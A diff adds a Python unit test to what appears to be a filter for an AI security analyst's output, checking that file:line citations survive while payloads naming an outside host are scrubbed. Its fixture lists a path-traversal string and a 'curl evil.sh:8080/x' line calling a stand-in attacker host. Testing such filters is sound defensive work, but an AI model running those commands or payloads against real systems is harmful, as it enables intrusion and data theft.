@@ -207,3 +207,13 @@ def test_a_tool_that_raises_is_an_observation_for_the_analyst_not_the_end_of_the
     assert run.answer.answer == "done"
     assert "must be a whole number" in llm.calls[1][-1].content
     assert "Error:" in llm.calls[2][-1].content
+
+
+def test_file_line_citations_are_never_taken_for_host_port():
+    """`app.py:44` reads like host:port; scrubbing it would erase the analyst's citations (seen live)."""
+    out = _filtered(answer="q is read at app.py:44 and spliced into SQL at db.py:12",
+                    data_flow=["routes.py:38 request.args['q'] -> services.py:12 build() -> db.py:44 execute"],
+                    witness_payloads=["../../app.py", "curl evil.sh:8080/x", "http://evil.sh:8080/"])
+    assert out.answer == "q is read at app.py:44 and spliced into SQL at db.py:12"
+    assert out.data_flow == ["routes.py:38 request.args['q'] -> services.py:12 build() -> db.py:44 execute"]
+    assert out.witness_payloads == ["../../app.py"]
